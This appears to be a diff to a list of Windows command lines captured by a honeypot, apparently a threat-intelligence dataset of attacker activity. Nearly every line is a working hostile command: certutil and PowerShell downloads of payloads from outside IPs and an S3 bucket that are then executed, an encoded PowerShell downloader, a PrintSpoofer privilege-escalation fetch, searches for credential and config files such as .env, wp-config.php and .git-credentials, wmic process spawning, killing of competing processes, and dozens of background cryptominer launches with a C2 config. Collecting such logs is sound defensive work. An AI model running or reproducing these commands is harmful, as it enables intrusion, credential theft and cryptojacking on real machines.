@@ -58,11 +58,11 @@ powershell.exe -NoP -NonI -EP Bypass -Command "&([ScriptBlock]::Create([Text.Enc
 (echo NEMESIIS-CPU=%NUMBER_OF_PROCESSORS%&for /f "delims=" %i in ('whoami') do @echo NEMESIIS-WHO=%i) > %TEMP%\n-d9d6ab103af44d16.out 2> %TEMP%\n-d9d6ab103af44d16.err & echo NEMESIIS-END:d9d6ab103af44d16>>%TEMP%\n-d9d6ab103af44d16.out
 bcc8e1553aa647d65908bb8e1752aabd3fd8a137e196cbb8dabaf5008690a68b
 d87b6b2d2c65d4ea70d38f796b292f8e85edc2fd07f243aab0e65fbfd89fd8ea
+exit
 (echo KH-APPPPOOLS & dir /b C:\inetpub\temp\appPools 2>nul & echo KH-VHOSTS & dir /ad /b "C:\inetpub\vhosts" 2>nul & dir /ad /b "C:\vhosts" 2>nul & dir /ad /b "D:\inetpub\vhosts" 2>nul & dir /ad /b "D:\vhosts" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (for %d in (C:) do @(echo KH-DRIVE:%d & dir /ad /b %d\ 2>nul & echo KH-LOOSE:%d & dir /b /a-d %d\ 2>nul)) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (powershell -NoP -NonI -c "Add-Type -A System.Web; [System.Web.HttpRuntime]::AppDomainAppPath") > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (type "C:\Windows\System32\inetsrv\config\applicationHost.config" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
-exit
 (dir /s /b /a-d "C:\Apache24\htdocs\*.env" "C:\Apache24\htdocs\.env.*" "C:\Apache24\htdocs\web.config" "C:\Apache24\htdocs\appsettings*.json" "C:\Apache24\htdocs\secrets.json" "C:\Apache24\htdocs\wp-config.php" "C:\Apache24\htdocs\config.php" "C:\Apache24\htdocs\configuration.php" "C:\Apache24\htdocs\database.php" "C:\Apache24\htdocs\settings.py" "C:\Apache24\htdocs\docker-compose.yml" "C:\Apache24\htdocs\docker-compose.yaml" "C:\Apache24\htdocs\.git-credentials" "C:\Apache24\htdocs\_netrc" "C:\Apache24\htdocs\.npmrc" "C:\Apache24\htdocs\.pypirc" "C:\Apache24\htdocs\credentials" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo
 (dir /s /b /a-d "C:\inetpub\wwwroot\*.env" "C:\inetpub\wwwroot\.env.*" "C:\inetpub\wwwroot\web.config" "C:\inetpub\wwwroot\appsettings*.json" "C:\inetpub\wwwroot\secrets.json" "C:\inetpub\wwwroot\wp-config.php" "C:\inetpub\wwwroot\config.php" "C:\inetpub\wwwroot\configuration.php" "C:\inetpub\wwwroot\database.php" "C:\inetpub\wwwroot\settings.py" "C:\inetpub\wwwroot\docker-compose.yml" "C:\inetpub\wwwroot\docker-compose.yaml" "C:\inetpub\wwwroot\.git-credentials" "C:\inetpub\wwwroot\_netrc" "C:\inetpub\wwwroot\.npmrc" "C:\inetpub\wwwroot\.pypirc" "C:\inetpub\wwwroot\credentials" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo
 (dir /s /b /a-d "C:\wamp64\www\*.env" "C:\wamp64\www\.env.*" "C:\wamp64\www\web.config" "C:\wamp64\www\appsettings*.json" "C:\wamp64\www\secrets.json" "C:\wamp64\www\wp-config.php" "C:\wamp64\www\config.php" "C:\wamp64\www\configuration.php" "C:\wamp64\www\database.php" "C:\wamp64\www\settings.py" "C:\wamp64\www\docker-compose.yml" "C:\wamp64\www\docker-compose.yaml" "C:\wamp64\www\.git-credentials" "C:\wamp64\www\_netrc" "C:\wamp64\www\.npmrc" "C:\wamp64\www\.pypirc" "C:\wamp64\www\credentials" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo
@@ -83,10 +83,10 @@ ver
 (systeminfo | findstr /B /C:Domain) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 echo 1
 powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAPQB7ACQAdAByAHUAZQB9AH0AYwBhAHQAYwBoAHsAfQA7AHQAcgB5AHsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9ACgAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMgAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMQApAH0AYwBhAHQAYwBoAHsAfQA7ACQAbwA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnADsAdAByAHkAewAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcAA6AC8ALwBmAGYAbwBrAGkAawBsAGwALgBjAGwAaQB1AGQAYgBlAHQALgBjAG8AbQAvAHMAeQBzAC8AUwB5AG4AYwBIAG8AcwB0AC4AZQB4AGUAJwAsACQAbwApAH0AYwBhAHQAYwBoAHsAIAB0AHIAeQB7ACAA
+set a=w& set b=.cmd& set F=%a%%b%& wmic process where "name='cmd.exe' and commandline like '%%F%%'" call terminate >nul 2>&1
 wmic process get name,commandline /format:list > "%TEMP%\pg_cl.txt" 2>&1
 wmic process where "name='cmd.exe' and commandline like '%w%.cmd%'" call terminate >nul 2>&1
 hostname
-set a=w& set b=.cmd& set F=%a%%b%& wmic process where "name='cmd.exe' and commandline like '%%F%%'" call terminate >nul 2>&1
 (cmd /c certutil -urlcache -split -f http://103.235.75.153:18080/k5.bat %TEMP%\k5.bat & %TEMP%\k5.bat 24cf) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (cmd /c start /b "" cmd /c "certutil -urlcache -split -f http://103.235.75.153:18080/k.bat C:\inetpub\wwwroot\K24cf.bat & C:\inetpub\wwwroot\K24cf.bat 24cf") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (dir C:\Windows\Temp\psf.exe 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
@@ -160,6 +160,7 @@ tasklist /fi "IMAGENAME eq dt_mcb.exe" /fo csv & rem xxxxxxxxxxxxxxxxxxxxxxxxxxx
 whoami 2>&1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w62bab.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w99836.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w9c5ff.cmd"
 (c"e""r""t""u""t""i""l" -"u""r""l""c""a""c""h""e" -split -f https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/Chrome-2.exe "C:\Windows\Temp\Chrome-2.exe" && cd /d "C:\Windows\Temp" && start "" /b "Chrome-2.exe" -start -restart -c "mkdir -p /tmp/system && cd /tmp/system && (command -v curl >/dev/null 2>&1 && curl -fL --retry 5 --connect-timeout 15 --max-time 300 -o lake https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/lake || wget -t 5 -T 30 -O lake https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/lake) && test -s lake && chmod 700 lake && exec sh ./lake" >NUL
 (c:\windows\temp\1c.exe) > %TEMP%\o 2> %TEMP%\e & echo END>>%TEMP%\o
 (certutil -urlcache -f https://github.com/itm4n/PrintSpoofer/releases/download/v1.0/PrintSpoofer64.exe C:\Windows\Temp\psf.exe 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
@@ -173,12 +174,15 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w2077b.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w25ae9.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w27d7b.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w2ca9c.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w3661e.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w3dd6f.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w3edad.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w4b887.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w4c4cd.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w51765.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w535e6.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w546a5.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w55992.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w55e4d.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5a9e0.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w606fb.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -196,6 +200,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w977f2.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w9a7d3.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w9e6ca.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wabb66.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\wacefb.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wae060.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wb0e98.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wb1ccb.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -203,15 +208,18 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\wb6939.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\wb9cdb.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wc70c1.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wc95d8.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\wca494.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wd36a8.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\we22ec.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wedac0.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\weddcb.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\wf18a6.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wff5b9.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 dir C:\Windows\Temp\dt_mcb.exe 2>&1 & dir C:\Windows\Temp\mrmcoreR.dll 2>&1 & rem xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx
 powershell -NoProfile -Command echo NMSgjqza
 start "" /b "%TEMP%\w62bab.cmd"
 start "" /b "%TEMP%\w99836.cmd"
+start "" /b "%TEMP%\w9c5ff.cmd"
 taskkill /f /im dt_mcb.exe 2>&1 & rem xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx
 type C:\Windows\Temp\p.txt 2>&1
 wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.153 443 NIcbiUZy.jpg nVSZQBC9fEIzCz3w7lkORozmj1m61SYo > C:\Windows\Temp\p.txt 2>&1" & rem xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx
@@ -4466,6 +4474,10 @@ cmd /c echo <honeypot> > C:\Windows\Temp\pubip.txt
 cmd /c echo http://54.227.207.17/images/abc.txt > C:\Windows\Temp\sources.txt
 cmd /c echo https://87.237.225.248/images/abc.txt > C:\Windows\Temp\sources.txt
 cmd /c start "" "C:\Windows\Temp\SyncHost.exe"
+echo T100524> C:/ProgramData/wuauclt.tmp
+echo T100968> C:/ProgramData/wuauclt.tmp
+echo T102470> C:/ProgramData/wuauclt.tmp
+echo T102932> C:/ProgramData/wuauclt.tmp
 echo T75219> C:/ProgramData/wuauclt.tmp
 echo T75369> C:/ProgramData/wuauclt.tmp
 echo T77168> C:/ProgramData/wuauclt.tmp
@@ -4520,7 +4532,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w31dc3.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w4a619.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w50bd6.cmd"
-%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w9c5ff.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w52ecb.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb9786.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb9b05.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wbbb03.cmd"
@@ -4896,7 +4908,7 @@ start "" /b "%TEMP%\w00761.cmd"
 start "" /b "%TEMP%\w31dc3.cmd"
 start "" /b "%TEMP%\w4a619.cmd"
 start "" /b "%TEMP%\w50bd6.cmd"
-start "" /b "%TEMP%\w9c5ff.cmd"
+start "" /b "%TEMP%\w52ecb.cmd"
 start "" /b "%TEMP%\wb9786.cmd"
 start "" /b "%TEMP%\wb9b05.cmd"
 start "" /b "%TEMP%\wbbb03.cmd"
